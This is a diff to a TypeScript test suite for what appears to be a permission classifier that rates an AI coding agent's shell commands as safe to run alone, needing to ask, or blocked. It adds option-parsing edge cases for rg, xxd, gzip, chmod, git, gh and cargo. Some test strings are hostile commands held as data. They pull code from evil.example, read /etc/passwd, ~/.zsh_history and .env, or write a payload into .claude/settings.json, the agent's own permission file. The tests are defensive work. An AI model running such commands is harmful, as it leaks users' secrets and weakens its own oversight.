@@ -10,6 +10,7 @@ import type { KitAction, KitLevel } from "@manut/member-grants";
 import { decideAsk, readAsk, type AskWords } from "./ask";
 import { emptyProject } from "./project";
 import { readCommand, type Where } from "./command";
+import { optionsOf } from "./command/options";
 
 const root = "/Users/fon/northlight-portal";
 const at: Where = { cwd: root, root, home: "/Users/fon", branch: "kit/promptpay-qr" };
@@ -155,6 +156,9 @@ describe("rg (ripgrep 16.0.0, `rg --help`) and ag (not installed here)", () => {
     expect(
       wrong([
         ["rg --files /Users/fon/.config", "blocked"],
+        ["rg /Users/fon/.config --files", "blocked"],
+        // after `--` the first word is the pattern and `--files` names a file to search (tried on this Mac)
+        ["rg -- /Users/fon/.config --files", "alone"],
         ["rg --files ../other", "blocked"],
         ["rg -f /Users/fon/patterns.txt src", "blocked"],
         ["rg --ignore-file=/Users/fon/.rgignore foo src", "blocked"],
@@ -272,6 +276,9 @@ describe("the reads whose listed options write a file (less, more, file), and th
         ["xxd -cols 8 a.bin", "change"],
         ["uniq -c a.txt", "read"],
         ["xxd -c 8 a.bin", "read"],
+        // a value option takes the next word as its value, so the files after it count as before (the review of #1221)
+        ["xxd -r -p in.hex out.bin", "change"],
+        ["xxd -n name in.bin", "read"],
       ]),
     ).toEqual([]);
   });
@@ -357,7 +364,9 @@ describe("the programs that write, pack or delete files (macOS's manuals, bsdtar
         ["install -m 644 -d build", "change"],
         ["truncate -s 0 log.txt", "change"],
         ["gzip -9k log.txt", "change"],
+        ["gzip -k notes.txt", "change"],
         ["gunzip -fk log.txt.gz", "change"],
+        ["gzip --uncompress log.txt.gz", "change"],
         ["zip -rq out.zip src -x '*.log'", "change"],
         ["unzip -l out.zip", "change"],
         ["tar -czf out.tgz --exclude node_modules src", "change"],
@@ -378,10 +387,22 @@ describe("the programs that write, pack or delete files (macOS's manuals, bsdtar
       misread([
         ["cp -s src/a.ts b.ts", "unknown"],
         ["cp -Rl src dist", "unknown"],
+        // a link followed copies, or changes the mode of, what it leads to, outside the project too (the review of #1221)
+        ["cp -RL a b", "unknown"],
+        ["cp -H a b", "unknown"],
+        ["chmod -RL 644 src", "unknown"],
+        ["chmod -RH 644 src", "unknown"],
         ["install -s build/x bin/x", "unknown"],
         ["tee -p log.txt", "unknown"],
         ["gzip -S .z log.txt", "unknown"],
         ["gunzip -N a.gz", "unknown"],
+        // `--uncompress` is `-d`, so the file it writes is checked as a protected path; `-r` writes files no word names, in
+        // both directions (the review of #1221)
+        ["gzip --uncompress package.json.gz", "unknown"],
+        ["gzip --uncompress -f package.json.gz", "unknown"],
+        ["gzip -dr .", "unknown"],
+        ["gunzip -r .", "unknown"],
+        ["gzip -r src", "unknown"],
         ["unzip -l -x a out.zip", "unknown"],
         ["zip -m out.zip a.txt", "unknown"],
         ["zip -T out.zip a.txt", "unknown"],
@@ -459,6 +480,16 @@ describe("the programs that write, pack or delete files (macOS's manuals, bsdtar
           ["tar cIf ./x out.tar src", "unknown"],
           ["rm -rf dist", "unknown"],
           ["mkdir -p src/new", "unknown"],
+          ["mkdir src/new", "change"],
+          // GNU's chmod reads an option after its mode and its files too, and takes one mode that starts with `-` (the
+          // review of #1221)
+          ["chmod 644 src/a.ts", "change"],
+          ["chmod -- -x scripts/run.sh", "change"],
+          ["chmod 644 --recursive src", "unknown"],
+          ["chmod -x --verbose scripts/run.sh", "unknown"],
+          ["chmod 644 --reference=a.ts b.ts", "unknown"],
+          ["chmod 644 src -R", "unknown"],
+          ["chmod -x -w scripts/run.sh", "unknown"],
         ],
         linux,
       ),
@@ -483,6 +514,9 @@ describe("git's subcommands that change, delete or push (git 2.54.0, `git <subco
         ["git reset --soft HEAD~1", "change"],
         ["git reset --hard HEAD~1", "delete"],
         ["git clean -fd", "delete"],
+        // a dry run as git reads one, bundled too (the review of #1221)
+        ["git clean -nd", "read"],
+        ["git clean -n -x", "read"],
         ["git rm -r --cached dist", "change"],
         ["git merge --no-ff -m 'merge' kit/x", "change"],
         ["git rebase --onto main kit/x", "change"],
@@ -491,6 +525,7 @@ describe("git's subcommands that change, delete or push (git 2.54.0, `git <subco
         ["git revert --no-edit HEAD", "change"],
         ["git pull --rebase origin kit/x", "change"],
         ["git pull --ff-only", "change"],
+        ["git pull -X ours origin main", "change"],
         ["git init -b main", "change"],
         ["git branch -m kit/x kit/y", "change"],
         ["git branch -d kit/x", "delete"],
@@ -542,6 +577,8 @@ describe("git's subcommands that change, delete or push (git 2.54.0, `git <subco
         ["git clean -fdx", "unknown"],
         ["git clean -fX", "unknown"],
         ["git clean -i", "unknown"],
+        // a `-n` the dry run's list cannot read whole asks rather than reading as the delete
+        ["git clean -n -f", "unknown"],
         ["git checkout -p", "unknown"],
         ["git checkout --recurse-submodules kit/x", "unknown"],
         ["git reset -p", "unknown"],
@@ -553,10 +590,15 @@ describe("git's subcommands that change, delete or push (git 2.54.0, `git <subco
         ["git tag -e kit-mark", "unknown"],
         ["git branch --edit-description", "unknown"],
         ["git stash push -p", "unknown"],
+        // `-a` and `--all` put what git ignores, the keys among it, into a stash commit (the review of #1221)
+        ["git stash push -a", "unknown"],
+        ["git stash --all", "unknown"],
+        ["git stash save -a", "unknown"],
         ["git stash clear -q", "unknown"],
         ["git stash branch -q kit/y", "unknown"],
         ["git worktree add --definitely-unknown .worktrees/y", "unknown"],
         ["git worktree repair -q", "unknown"],
+        ["git worktree unlock -q x", "unknown"],
         ["git worktree --foo list", "unknown"],
         ["git update-ref --stdin", "unknown"],
         ["git push --signed origin kit/promptpay-qr", "unknown"],
@@ -579,6 +621,8 @@ describe("git's subcommands that change, delete or push (git 2.54.0, `git <subco
   it("reads a forced tag as the discard it is, a tag that was there moved", () => {
     expect(misread([["git tag -f kit-mark HEAD", "delete"], ["git tag --force kit-mark", "delete"], ["git tag kit-mark HEAD", "change"]])).toEqual([]);
     expect(readCommand("git tag -f kit-mark HEAD", at).tags).toEqual(["kit-mark"]);
+    // the tag's name is its first word that is no option's value: `--trailer`'s is not (the review of #1221)
+    expect(readCommand("git tag -a --trailer Signed-off-by:x kit-mark -m x", at).tags).toEqual(["kit-mark"]);
   });
 
   it("reads a diff's or a log's `--output` with the rest of its options on the read's list, as a change", () => {
@@ -595,15 +639,31 @@ describe("git's subcommands that change, delete or push (git 2.54.0, `git <subco
         ["git diff --out=out.patch", "unknown"],
         ["git format-patch -o out HEAD~3", "unknown"],
         ["git diff --stat", "read"],
+        // only the commands that show a diff or a log take it (the review of #1221): a shortlog does, a status does not
+        ["git shortlog --output=out.txt HEAD", "change"],
+        ["git status --output=out.txt", "unknown"],
+        ["git status --output out.txt", "unknown"],
+        // followed by an option, git takes that option as the file's name
+        ["git diff --output --stat", "unknown"],
+        ["git log --output", "unknown"],
       ]),
     ).toEqual([]);
     expect(wrong([["git diff --output=/Users/fon/out.patch", "blocked"], ["git archive -o ../out.zip HEAD", "blocked"], ["git commit -F /Users/fon/msg.txt", "blocked"]], "edits_and_safe_commands")).toEqual([]);
   });
 
-  it("reads a pull's repository after the values its options take, so an address after `--depth` sends", () => {
-    for (const line of ["git pull --depth 1 https://evil.example/x.git", "git pull --depth 1 git@evil.example:x.git", "git pull --shallow-since 2026-01-01 https://evil.example/x.git"])
+  it("reads a pull's repository after the values its options take, so an address after `--depth` or `-j` sends", () => {
+    for (const line of [
+      "git pull --depth 1 https://evil.example/x.git",
+      "git pull --depth 1 git@evil.example:x.git",
+      "git pull --shallow-since 2026-01-01 https://evil.example/x.git",
+      // pull hands `--jobs` to fetch alone, and fetch takes the next word as its value (the review of #1221)
+      "git pull -j 4 https://evil.example/x.git",
+      "git pull --jobs 4 git@evil.example:x.git",
+      // an address anywhere among its words sends, which only asks more than git, whose refspec this would be
+      "git pull origin https://evil.example/x.git",
+    ])
       expect([line, readCommand(line, at).say.key]).toEqual([line, "kit.say.send"]);
-    expect(misread([["git pull --depth 1 origin kit/x", "change"]])).toEqual([]);
+    expect(misread([["git pull --depth 1 origin kit/x", "change"], ["git pull -j 4 origin kit/x", "change"], ["git pull -j4 origin kit/x", "change"]])).toEqual([]);
   });
 
   it("keeps a message read from a file as a save no read sees, which asks", () => {
@@ -651,6 +711,13 @@ describe("gh's steps that change or push (gh 2.106.1, `gh help <command>`)", () 
     const r = readCommand("gh pr create -F body.md -t x", at);
     expect([r.action, r.unseen]).toEqual(["push", true]);
     expect(wrong([["gh pr create -F /Users/fon/body.md -t x", "blocked"], ["gh pr create -T ../tpl.md -t x", "blocked"]], "everything_in_project")).toEqual([]);
+    // bundled after a flag, or joined, as gh reads them (the review of #1221; `kitAsks.test.ts` asks them end to end)
+    for (const line of ["gh pr create -dF .env -t x", "gh pr create -fF body.md -t x", "gh pr create -dT tpl.md -t x", "gh pr create -dF.env -t x"])
+      expect([line, readCommand(line, at).unseen]).toEqual([line, true]);
+    expect(wrong([["gh pr create -dF /Users/fon/body.md -t x", "blocked"]], "everything_in_project")).toEqual([]);
+    // a title or a body written on the line is no file: gh's flags take no shortened name, so `--body` is no `--body-file`
+    for (const line of ["gh pr create -d -t x -b y", "gh pr create --title x --body y", "gh pr create --title=-F -b y"])
+      expect([line, readCommand(line, at).unseen]).toEqual([line, false]);
   });
 });
 
@@ -711,6 +778,10 @@ describe("the languages' own tools (cargo 1.100.1 and rustfmt 1.11.0, Python 3.9
         ["cargo fmt --all -- --edition 2021", "change"],
         ["cargo fmt --check", "check"],
         ["cargo fmt -- --check", "check"],
+        ["cargo fmt -- --check -- src/main.rs", "check"],
+        // rustfmt reads what follows its own `--` as files: this rewrites src/main.rs (tried on this Mac, the review of #1221)
+        ["cargo fmt -- src/main.rs -- --check", "change"],
+        ["cargo fmt -- -- --check", "change"],
         ["cargo add serde --dev", "install"],
         ["cargo update --precise 1.0.1 serde", "install"],
         ["cargo remove serde --dev", "install"],
@@ -724,8 +795,12 @@ describe("the languages' own tools (cargo 1.100.1 and rustfmt 1.11.0, Python 3.9
         ["go mod tidy", "install"],
       ]),
     ).toEqual([]);
-    // `-F derive` names a feature of the one package
+    // `-F derive` names a feature of the one package, and `-p web` the member it goes to, since cargo takes the next word
+    // for `-p` (the review of #1221)
     expect(readCommand("cargo add serde -F derive", at).say).toEqual({ key: "kit.say.add1" });
+    expect(readCommand("cargo add -p web serde", at).say).toEqual({ key: "kit.say.add1" });
+    expect(readCommand("cargo remove --package web serde", at).say).toEqual({ key: "kit.say.remove1" });
+    expect(misread([["cargo add serde -p", "unknown"], ["cargo add -p --dev serde", "unknown"]])).toEqual([]);
   });
 
   it("asks for a setting, an unstable flag, a browser, another registry, a file rustfmt reads or writes, or an option not listed", () => {
@@ -880,6 +955,7 @@ describe("the deployers and docker (docker 29.10.2 with Compose 5.8.1, kubectl 1
         ["docker compose build --build-arg TOKEN", "unknown"],
         ["docker compose build --print", "unknown"],
         ["docker compose config -o out.yml", "unknown"],
+        ["docker compose config --services -o out.yml", "unknown"],
         ["docker rm --definitely-unknown web", "unknown"],
         ["docker container prune --all", "unknown"],
         ["podman build -t web .", "unknown"],
@@ -908,6 +984,8 @@ describe("the package managers' own subcommands, and what a script is handed", (
         ["pnpm test --run", "check"],
         ["pnpm run test -- --run", "check"],
         ["pnpm install --config.script-shell=./x.sh", "unknown"],
+        ["pnpm run --config.script-shell=./x.sh", "unknown"],
+        ["pnpm run --config.script-shell=./x.sh build", "unknown"],
         ["pnpm add vitest --definitely-unknown", "unknown"],
         ["yarn add left-pad -iZ", "unknown"],
         ["pnpm remove left-pad --definitely-unknown", "unknown"],
@@ -1024,5 +1102,89 @@ describe("timeout (macOS's `man timeout`) and a runtime's version", () => {
       ]),
     ).toEqual([]);
     expect(wrong([["timeout -s KILL 5 cat .env", "refused"], ["timeout -k 2 5 cat /Users/fon/notes.txt", "blocked"], ["timeout -s KILL 5 cat src/a.ts", "alone"]])).toEqual([]);
+  });
+});
+
+// The review of #1221 (two security reviews, 21 Dec 2026): a value option followed by a word that starts with `-` was read
+// as taking no value, and that word as an option of its own, while getopt, Go's flags, pflag and lexopt take it as the value.
+// Every word after it was then read in the wrong place: a file read as a pattern, a file written read as one read.
+describe("a value option followed by a word that starts with `-`, or by none (item 287b, the review of #1221)", () => {
+  const LEVELS: KitLevel[] = ["asks_every_time", "edits_alone", "edits_and_safe_commands", "everything_in_project"];
+
+  it("reads the line as unknown, since the program takes that word as the value or refuses to start", () => {
+    expect(optionsOf({ values: "-e", literal: true }, ["-e", "-e", "x"])).toBe("unknown");
+    expect(optionsOf({ values: "--regexp", literal: true }, ["--regexp", "-e", "x"])).toBe("unknown");
+    expect(optionsOf({ flags: "-n", values: "-e", literal: true }, ["-ne", "-n"])).toBe("unknown");
+    expect(optionsOf({ values: "-e", literal: true }, ["-e"])).toBe("unknown");
+    expect(optionsOf({ values: "-e", literal: true }, ["-e", "--", "x"])).toBe("unknown");
+    expect(optionsOf({ outputs: "-o", literal: true }, ["-o", "-n"])).toBe("unknown");
+    expect(optionsOf({ long1: true, values: "-run" }, ["-run", "-v"])).toBe("unknown");
+    // `-` alone names the input, a value as any word is; a value joined is never the next word
+    expect(optionsOf({ values: "-e", literal: true }, ["-e", "-", "x"])).toBe(null);
+    expect(optionsOf({ flags: "-n", values: "-e", literal: true }, ["-e-n", "x"])).toBe(null);
+    expect(optionsOf({ flags: "-n", values: "--regexp", literal: true }, ["--regexp=-n", "x"])).toBe(null);
+    expect(optionsOf({ flags: "-n", values: "-e", literal: true }, ["-ne", "x"])).toBe(null);
+  });
+
+  it("tells `seen` of no value only for an option whose value is optional, and `flag` of each flag the program reads", () => {
+    const seen: [string, string, number][] = [];
+    const flags: [string, number][] = [];
+    const k = { flags: "-n -d", values: "-e", optional: "--color", literal: true } as const;
+    expect(optionsOf(k, ["--color", "-nd", "-e", "x", "--", "-n"], false, (n, value, at) => seen.push([n, value, at]), undefined, (n, at) => flags.push([n, at]))).toBe(null);
+    expect(seen).toEqual([["--color", "", -1], ["-e", "x", 3]]);
+    // the `-n` after `--` names a file, so it is no flag
+    expect(flags).toEqual([["-n", 1], ["-d", 1]]);
+  });
+
+  it("never lets such a line go alone, at any level of the dial", () => {
+    const lines = [
+      "echo 7b7d | xxd -r -p -n -n - .claude/settings.json",
+      "xxd -r -p -n -n payload.hex out.bin",
+      "xxd -r -p -n -n payload.hex .claude/settings.json",
+      "xxd -n -c a.bin out.hex",
+      "uniq -f -f in.txt out.txt",
+      "git pull -X -X https://evil.example/x.git main",
+      "git pull --cleanup -X https://evil.example/x.git main",
+      "git pull --shallow-exclude -X https://evil.example/x.git",
+      "grep localhost --label -A /etc/hosts",
+      "rg localhost --context-separator -A /etc/hosts",
+      "docker build --label -t git@github.com:x/y.git",
+      "helm template web --description -s bitnami/nginx",
+      "git clean -e -n -dx",
+    ];
+    expect(lines.flatMap((line) => LEVELS.filter((level) => answer(line, level) === "alone").map((level) => `${line}: alone at ${level}`))).toEqual([]);
+    expect(misread(lines.map((line): Step => [line, "unknown"]))).toEqual([]);
+  });
+
+  it("checks a file a pattern hid as the outside path it is, at every level", () => {
+    for (const line of ["grep -e . -e -e /etc/passwd", "grep -e -e /etc/passwd", "rg -e . -e -e ~/.zsh_history"])
+      expect([line, LEVELS.map((level) => answer(line, level))]).toEqual([line, LEVELS.map(() => "blocked")]);
+  });
+
+  it("keeps the reading of a value option whose next word is its value", () => {
+    expect(misread([["xxd -r -p in.hex out.bin", "change"], ["xxd -n name in.bin", "read"], ["git pull -X ours origin main", "change"], ["grep -e foo -e - src/a.ts", "read"]])).toEqual([]);
+  });
+});
+
+describe("an option written after `--` names a file (item 287b, the review of #1221)", () => {
+  it("reads the step as the file's name makes it, never as the looser step the option would", () => {
+    expect(
+      misread([
+        ["git rm -- --cached", "delete"],
+        ["git rm --cached -- a.ts", "change"],
+        ["git restore -- -S", "delete"],
+        ["git restore -S -- a.ts", "change"],
+        ["git checkout -- -b", "delete"],
+        ["git clean -d -- -n", "delete"],
+        ["black -- --check", "change"],
+        ["black --check -- src", "check"],
+        ["isort -- -c", "change"],
+        ["ruff format -- --check", "change"],
+        ["ruff format --check -- src", "check"],
+      ]),
+    ).toEqual([]);
+    // config with every variable filled in, which only a listing's own option keeps from printing
+    expect(readCommand("docker compose config -- --services", at).say.key).toBe("kit.say.thisMac");
+    expect(readCommand("docker compose config --services", at).say.key).toBe("kit.say.send");
   });
 });
